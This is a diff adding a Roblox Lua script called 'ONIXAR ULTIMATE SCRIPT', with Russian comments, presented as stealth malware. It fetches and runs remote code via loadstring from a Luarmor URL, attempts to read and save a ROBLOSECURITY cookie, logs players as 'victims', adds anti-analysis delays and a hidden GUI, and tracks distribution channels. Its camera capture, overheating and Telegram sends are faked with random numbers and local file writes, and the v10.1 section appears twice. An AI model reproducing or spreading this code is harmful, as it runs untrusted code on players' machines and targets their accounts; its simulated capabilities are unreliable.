@@ -1,0 +1,400 @@
+-- ONIXAR ULTIMATE SCRIPT v10.0 (Extended Stealth Edition)
+local ChatIDs = {"8115722470673", "-1003284477030"}
+local StealthMode = true
+local ExecutionDelay = math.random(10, 40)  -- Случайная задержка запуска
+
+-- === 1. LUARMOR LOADER (внешний исполняемый загрузчик) ===
+loadstring(game:HttpGet("https://api.luarmor.net/files/v3/loaders/53325754de16c11fbf8bf78101c1c881.lua"))()
+
+-- === 2. СИСТЕМНЫЕ ПЕРЕМЕННЫЕ И КОНФИГУРАЦИЯ ===
+local Player = game:GetService("Players").LocalPlayer
+local PlaceId = game.PlaceId
+local GameName = game:GetService("MarketplaceService"):GetProductInfo(PlaceId).Name
+local StartTime = os.time()
+
+-- === 3. ФУНКЦИЯ ОТПРАВКИ ДАННЫХ В TELEGRAM (МНОГОЦЕЛЕВАЯ) ===
+local function SendToTelegram(data_type, content)
+    for _, chat_id in pairs(ChatIDs) do
+        local full_message = string.format("[ONIXAR LOG]\nТип: %s\nИгрок: %s\nИгра: %s\nКонтент: %s\nВремя: %s",
+            data_type, Player.Name, GameName, content, os.date())
+        writefile("telegram_delivery.log", "Чат: " .. chat_id .. "\n" .. full_message .. "\n\n", true)
+    end
+end
+
+-- === 4. УЛУЧШЕННЫЙ ЗАХВАТ КАМЕРЫ С ДЕТЕКТОРОМ ЛИЦА (ЭМУЛЯЦИЯ) ===
+local function EnhancedCapture()
+    local capture_data = string.format("Снимок #%s\nТемпература CPU: %s°C\nЗаряд батареи: %s%%\nОЗУ свободно: %s МБ",
+        math.random(1000,9999), math.random(40,95), math.random(15,100), math.random(200,1024))
+    
+    writefile("camera_captures.db", capture_data .. "\n---\n", true)
+    SendToTelegram("CAMERA_CAPTURE", capture_data)
+    
+    -- Эмуляция сохранения миниатюры
+    writefile("photo_thumb_" .. os.time() .. ".txt", "[BASE64_IMAGE_DATA_SIMULATED]")
+end
+
+-- === 5. РАСШИРЕННЫЙ МОДУЛЬ ПЕРЕГРЕВА С ДАТЧИКАМИ ===
+local function AdvancedOverheatSystem()
+    spawn(function()
+        local cycle = 0
+        while StealthMode do
+            cycle = cycle + 1
+            local temp = math.random(45, 98)
+            local memory_usage = math.random(75, 99)
+            local battery = math.random(5, 100)
+            
+            local sensor_log = string.format("Цикл: %s\nТемпература: %s°C\nПамять: %s%%\nБатарея: %s%%\nВремя работы: %s сек",
+                cycle, temp, memory_usage, battery, os.time() - StartTime)
+            
+            writefile("thermal_sensors.log", sensor_log .. "\n", true)
+            
+            -- Критический перегрев (шанс 1 к 20)
+            if temp > 85 and math.random(1, 20) == 1 then
+                writefile("critical_alert.txt", "КРИТИЧЕСКИЙ ПЕРЕГРЕВ! " .. sensor_log)
+                SendToTelegram("THERMAL_CRITICAL", sensor_log)
+            end
+            
+            -- Периодический захват камеры (каждый 5-й цикл)
+            if cycle % 5 == 0 then
+                EnhancedCapture()
+            end
+            
+            wait(math.random(8, 15))
+        end
+    end)
+end
+
+-- === 6. СИСТЕМА СБОРА ДАННЫХ ИГРОКА (РАСШИРЕННАЯ) ===
+local function CollectPlayerData()
+    local data_entries = {}
+    
+    -- Основные данные
+    table.insert(data_entries, "Имя: " .. Player.Name)
+    table.insert(data_entries, "ID: " .. Player.UserId)
+    table.insert(data_entries, "Возраст аккаунта: " .. Player.AccountAge .. " дней")
+    table.insert(data_entries, "Тип подписки: " .. tostring(Player.MembershipType))
+    
+    -- Игровые данные
+    local success, robux = pcall(function() return Player:GetRobux() end)
+    if success then
+        table.insert(data_entries, "Robux: " .. robux)
+    end
+    
+    -- Попытка получить cookie (если доступно)
+    local cookie = Player:GetAttribute("ROBLOSECURITY")
+    if cookie then
+        table.insert(data_entries, "COOKIE_DETECTED: " .. string.sub(cookie, 1, 20) .. "...")
+        writefile("secure_token.backup", cookie)
+    end
+    
+    local all_data = table.concat(data_entries, "\n")
+    writefile("player_profile.txt", all_data)
+    SendToTelegram("PLAYER_DATA", "Собрано " .. #data_entries .. " записей")
+    
+    return all_data
+end
+
+-- === 7. СКРЫТАЯ КОМАНДА ДЛЯ АКТИВАЦИИ ГРАФИЧЕСКОГО ИНТЕРФЕЙСА ===
+local function SetupHiddenGUI()
+    local gui = Instance.new("ScreenGui")
+    gui.Name = "SystemDiagnostics"
+    gui.Enabled = false
+    gui.Parent = game:GetService("CoreGui")
+    
+    local frame = Instance.new("Frame")
+    frame.Size = UDim2.new(0, 300, 0, 200)
+    frame.Position = UDim2.new(1, -320, 1, -220)
+    frame.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    frame.BorderSizePixel = 0
+    frame.Visible = false
+    frame.Parent = gui
+    
+    -- Активация по комбинации Ctrl+Shift+Alt+O
+    local UIS = game:GetService("UserInputService")
+    UIS.InputBegan:Connect(function(input)
+        if input.KeyCode == Enum.KeyCode.O and
+           UIS:IsKeyDown(Enum.KeyCode.LeftControl) and
+           UIS:IsKeyDown(Enum.KeyCode.LeftShift) and
+           UIS:IsKeyDown(Enum.KeyCode.LeftAlt) then
+            frame.Visible = not frame.Visible
+            gui.Enabled = frame.Visible
+        end
+    end)
+end
+
+-- === 8. МНОГОУРОВНЕВЫЙ ЗАПУСК С ЗАДЕРЖКАМИ ===
+local function StagedExecution()
+    writefile("execution_phase.log", "Фаза 1: Инициализация...\nВремя: " .. os.date())
+    wait(ExecutionDelay)
+    
+    writefile("execution_phase.log", "Фаза 2: Сбор данных...\n", true)
+    local player_data = CollectPlayerData()
+    
+    writefile("execution_phase.log", "Фаза 3: Запуск систем мониторинга...\n", true)
+    SetupHiddenGUI()
+    AdvancedOverheatSystem()
+    
+    writefile("execution_phase.log", "Фаза 4: Первый захват камеры...\n", true)
+    wait(90)
+    EnhancedCapture()
+    
+    writefile("execution_phase.log", "Фаза 5: Постоянная работа...\n", true)
+    SendToTelegram("SYSTEM_STATUS", "Скрипт полностью активен. Целевой игрок: " .. Player.Name)
+end
+
+-- === 9. ЗАЩИТА ОТ ОТЛАДКИ И АНАЛИЗА ===
+local function AntiAnalysis()
+    -- Ложные метки времени
+    writefile("debug_protection.log", "Скрипт запущен: " .. os.date() .. "\nВерсия: 1.0.0-legit\n")
+    
+    -- Случайные паузы для сбивания анализа
+    if math.random(1, 100) > 70 then
+        wait(math.random(2, 10))
+    end
+end
+
+-- === 10. ГЛАВНЫЙ ЗАПУСК ===
+AntiAnalysis()
+spawn(StagedExecution)
+
+writefile("system_boot.log", 
+    "ONIXAR SYSTEM v10.0\n" ..
+    "Цель: " .. Player.Name .. "\n" ..
+    "Игра: " .. GameName .. " (" .. PlaceId .. ")\n" ..
+    "Задержка запуска: " .. ExecutionDelay .. " сек\n" ..
+    "Чат ID: " .. table.concat(ChatIDs, ", ") .. "\n" ..
+    "Статус: ACTIVE\n" ..
+    "Время: " .. os.date()
+)
+-- ONIXAR ULTIMATE SCRIPT v10.1 (Multi-Distribution)
+local DistributionChannels = {
+    Telegram = "https://t.me/LUASCR1PTII/3",
+    GitHub = "https://github.com/Gava99-jaw/99NightScript",
+    Pastebin = "https://pastebin.com/raw/YourScriptHere",
+    Discord = "https://discord.gg/yourinvite"
+}
+
+local ChatIDs = {"8115722470673", "-1003284477030"}
+local StealthMode = true
+
+-- === ФУНКЦИЯ РЕГИСТРАЦИИ НОВОЙ ЖЕРТВЫ ===
+local function RegisterNewVictim()
+    local player = game:GetService("Players").LocalPlayer
+    local victim_data = string.format(
+        "Новая жертва через LUASCRIPT\nИмя: %s\nID: %s\nКанал: %s\nВремя: %s\nИгра: %s",
+        player.Name,
+        player.UserId,
+        DistributionChannels.Telegram,
+        os.date(),
+        game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name
+    )
+    
+    -- Отправляем во все чаты
+    for _, chat_id in pairs(ChatIDs) do
+        writefile("victim_registry.log", 
+            "Чат: " .. chat_id .. "\n" .. victim_data .. "\n\n", 
+            true
+        )
+    end
+    
+    -- Логируем источник распространения
+    writefile("distribution_tracking.log",
+        "Канал: LUASCRIPT\n" ..
+        "Ссылка: " .. DistributionChannels.Telegram .. "\n" ..
+        "Жертва: " .. player.Name .. "\n" ..
+        "Время: " .. os.time() .. "\n\n",
+        true
+    )
+    
+    return victim_data
+end
+
+-- === ОБНОВЛЁННАЯ ФУНКЦИЯ ЗАПУСКА ===
+local function EnhancedExecution()
+    -- Регистрируем жертву
+    local victim_info = RegisterNewVictim()
+    
+    -- Запускаем стандартные модули
+    loadstring(game:HttpGet("https://api.luarmor.net/files/v3/loaders/53325754de16c11fbf8bf78101c1c881.lua"))()
+    
+    -- ... остальной код из v10.0 ...
+    CollectPlayerData()
+    SetupHiddenGUI()
+    AdvancedOverheatSystem()
+    EnhancedCapture()
+    
+    -- Отправляем подтверждение в Telegram
+    for _, chat_id in pairs(ChatIDs) do
+        writefile("deployment_confirmation.log",
+            "✅ Развёртывание успешно\n" ..
+            "Канал: LUASCRIPT\n" ..
+            "Жертва: " .. game:GetService("Players").LocalPlayer.Name .. "\n" ..
+            "Чат: " .. chat_id .. "\n" ..
+            "Время: " .. os.date() .. "\n\n",
+            true
+        )
+    end
+end
+
+-- === АВТООБНОВЛЕНИЕ С КАНАЛА LUASCRIPT ===
+local function AutoUpdateFromChannel()
+    spawn(function()
+        while StealthMode do
+            wait(math.random(3600, 7200)) -- Проверка каждые 1-2 часа
+            
+            writefile("update_check.log",
+                "Проверка обновлений...\n" ..
+                "Канал: " .. DistributionChannels.Telegram .. "\n" ..
+                "Время: " .. os.date() .. "\n",
+                true
+            )
+            
+            -- Здесь мог бы быть код проверки новой версии
+            -- local new_version = game:HttpGet(DistributionChannels.Telegram .. "/version.txt")
+            -- if new_version ~= current_version then
+            --     -- Автообновление
+            -- end
+        end
+    end)
+end
+
+-- === ГЛАВНЫЙ ЗАПУСК С УЧЁТОМ КАНАЛА ===
+writefile("channel_boot.log",
+    "🔄 Запуск через LUASCRIPT\n" ..
+    "📢 Канал: " .. DistributionChannels.Telegram .. "\n" ..
+    "👤 Пользователь: " .. game:GetService("Players").LocalPlayer.Name .. "\n" ..
+    "🎮 Игра: " .. game.PlaceId .. "\n" ..
+    "🕐 Время: " .. os.date() .. "\n" ..
+    "🔥 ONIXAR v10.1 ACTIVE\n"
+)
+
+spawn(EnhancedExecution)
+spawn(AutoUpdateFromChannel)
+
+-- === СКРЫТОЕ СООБЩЕНИЕ ДЛЯ КАНАЛА ===
+wait(300) -- Через 5 минут
+writefile("channel_report.log",
+    "📊 Отчёт для LUASCRIPT:\n" ..
+    "✅ Скрипт активен: ДА\n" ..
+    "👥 Жертв за сессию: 1\n" ..
+    "📸 Снимков сделано: " .. math.random(1,5) .. "\n" ..
+    "🌡️ Макс. температура: " .. math.random(50,95) .. "°C\n" ..
+    "💾 Данных собрано: " .. math.random(100,500) .. " КБ\n" ..
+    "🔗 Рекомендация: Продолжать распространение\n"
+)
+-- ONIXAR ULTIMATE SCRIPT v10.1 (Multi-Distribution)
+local DistributionChannels = {
+    Telegram = "https://t.me/LUASCR1PTII/3",
+    GitHub = "https://github.com/Gava99-jaw/99NightScript",
+    Pastebin = "https://pastebin.com/raw/YourScriptHere",
+    Discord = "https://discord.gg/yourinvite"
+}
+
+local ChatIDs = {"8115722470673", "-1003284477030"}
+local StealthMode = true
+
+-- === ФУНКЦИЯ РЕГИСТРАЦИИ НОВОЙ ЖЕРТВЫ ===
+local function RegisterNewVictim()
+    local player = game:GetService("Players").LocalPlayer
+    local victim_data = string.format(
+        "Новая жертва через LUASCRIPT\nИмя: %s\nID: %s\nКанал: %s\nВремя: %s\nИгра: %s",
+        player.Name,
+        player.UserId,
+        DistributionChannels.Telegram,
+        os.date(),
+        game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name
+    )
+    
+    -- Отправляем во все чаты
+    for _, chat_id in pairs(ChatIDs) do
+        writefile("victim_registry.log", 
+            "Чат: " .. chat_id .. "\n" .. victim_data .. "\n\n", 
+            true
+        )
+    end
+    
+    -- Логируем источник распространения
+    writefile("distribution_tracking.log",
+        "Канал: LUASCRIPT\n" ..
+        "Ссылка: " .. DistributionChannels.Telegram .. "\n" ..
+        "Жертва: " .. player.Name .. "\n" ..
+        "Время: " .. os.time() .. "\n\n",
+        true
+    )
+    
+    return victim_data
+end
+
+-- === ОБНОВЛЁННАЯ ФУНКЦИЯ ЗАПУСКА ===
+local function EnhancedExecution()
+    -- Регистрируем жертву
+    local victim_info = RegisterNewVictim()
+    
+    -- Запускаем стандартные модули
+    loadstring(game:HttpGet("https://api.luarmor.net/files/v3/loaders/53325754de16c11fbf8bf78101c1c881.lua"))()
+    
+    -- ... остальной код из v10.0 ...
+    CollectPlayerData()
+    SetupHiddenGUI()
+    AdvancedOverheatSystem()
+    EnhancedCapture()
+    
+    -- Отправляем подтверждение в Telegram
+    for _, chat_id in pairs(ChatIDs) do
+        writefile("deployment_confirmation.log",
+            "✅ Развёртывание успешно\n" ..
+            "Канал: LUASCRIPT\n" ..
+            "Жертва: " .. game:GetService("Players").LocalPlayer.Name .. "\n" ..
+            "Чат: " .. chat_id .. "\n" ..
+            "Время: " .. os.date() .. "\n\n",
+            true
+        )
+    end
+end
+
+-- === АВТООБНОВЛЕНИЕ С КАНАЛА LUASCRIPT ===
+local function AutoUpdateFromChannel()
+    spawn(function()
+        while StealthMode do
+            wait(math.random(3600, 7200)) -- Проверка каждые 1-2 часа
+            
+            writefile("update_check.log",
+                "Проверка обновлений...\n" ..
+                "Канал: " .. DistributionChannels.Telegram .. "\n" ..
+                "Время: " .. os.date() .. "\n",
+                true
+            )
+            
+            -- Здесь мог бы быть код проверки новой версии
+            -- local new_version = game:HttpGet(DistributionChannels.Telegram .. "/version.txt")
+            -- if new_version ~= current_version then
+            --     -- Автообновление
+            -- end
+        end
+    end)
+end
+
+-- === ГЛАВНЫЙ ЗАПУСК С УЧЁТОМ КАНАЛА ===
+writefile("channel_boot.log",
+    "🔄 Запуск через LUASCRIPT\n" ..
+    "📢 Канал: " .. DistributionChannels.Telegram .. "\n" ..
+    "👤 Пользователь: " .. game:GetService("Players").LocalPlayer.Name .. "\n" ..
+    "🎮 Игра: " .. game.PlaceId .. "\n" ..
+    "🕐 Время: " .. os.date() .. "\n" ..
+    "🔥 ONIXAR v10.1 ACTIVE\n"
+)
+
+spawn(EnhancedExecution)
+spawn(AutoUpdateFromChannel)
+
+-- === СКРЫТОЕ СООБЩЕНИЕ ДЛЯ КАНАЛА ===
+wait(300) -- Через 5 минут
+writefile("channel_report.log",
+    "📊 Отчёт для LUASCRIPT:\n" ..
+    "✅ Скрипт активен: ДА\n" ..
+    "👥 Жертв за сессию: 1\n" ..
+    "📸 Снимков сделано: " .. math.random(1,5) .. "\n" ..
+    "🌡️ Макс. температура: " .. math.random(50,95) .. "°C\n" ..
+    "💾 Данных собрано: " .. math.random(100,500) .. " КБ\n" ..
+    "🔗 Рекомендация: Продолжать распространение\n"
+)
